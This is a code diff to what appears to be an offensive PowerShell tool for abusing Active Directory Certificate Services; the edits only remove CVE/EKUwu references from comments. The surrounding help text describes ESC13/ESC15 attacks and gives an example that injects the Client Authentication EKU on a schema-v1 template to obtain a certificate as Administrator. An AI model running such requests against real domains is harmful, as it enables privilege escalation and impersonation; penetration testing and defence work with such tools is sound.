@@ -98,7 +98,7 @@ function New-PKCS10Request {
 
         if ($ApplicationPolicies -and $ApplicationPolicies.Count -gt 0) {
             # ESC13/ESC15: inject Microsoft Application Policies (szOID_APPLICATION_CERT_POLICIES).
-            # On schema-v1 templates (CVE-2024-49019/EKUwu) these are not sanitised, so
+            # On schema-v1 templates these are not sanitised, so
             # arbitrary EKUs (e.g. Client Authentication, Certificate Request Agent) can
             # be requested even when the template does not list them.
             $apExtension = New-ApplicationPoliciesExtension -PolicyOIDs $ApplicationPolicies
@@ -384,7 +384,7 @@ function New-NTDSCASecurityExtension {
 <#
 .SYNOPSIS
     Builds the Microsoft Application Policies extension (szOID_APPLICATION_CERT_POLICIES,
-    1.3.6.1.4.1.311.21.10) for ESC13/ESC15 (EKUwu / CVE-2024-49019).
+    1.3.6.1.4.1.311.21.10) for ESC13/ESC15.
 .DESCRIPTION
     Encodes a CertificatePolicies value (SEQUENCE OF PolicyInformation, each just a
     policyIdentifier OID, no qualifiers) - the same shape as RFC 5280 certificatePolicies.
@@ -1715,7 +1715,7 @@ function Request-ADCSCertificate {
     Prefer -UPN and -DNS parameters for simpler usage.
 
 .PARAMETER ApplicationPolicies
-    ESC13/ESC15 (EKUwu / CVE-2024-49019): inject Microsoft Application Policy OIDs
+    ESC13/ESC15: inject Microsoft Application Policy OIDs
     into the request via the szOID_APPLICATION_CERT_POLICIES extension
     (1.3.6.1.4.1.311.21.10). On schema-v1 templates these are not sanitised, so EKUs
     the template does not list can be obtained. Accepts raw OIDs or friendly names:
@@ -1803,7 +1803,7 @@ function Request-ADCSCertificate {
 
 .EXAMPLE
     Request-ADCSCertificate -TemplateName "WebServer" -ApplicationPolicies "Client Authentication" -UPN "administrator@contoso.com"
-    ESC15 (EKUwu): inject the Client Authentication EKU on a schema-v1 template to get an auth-capable cert as Administrator.
+    ESC15: inject the Client Authentication EKU on a schema-v1 template to get an auth-capable cert as Administrator.
 
 .EXAMPLE
     # ESC15 variant B: turn a schema-v1 cert into an enrollment agent, then chain ESC3
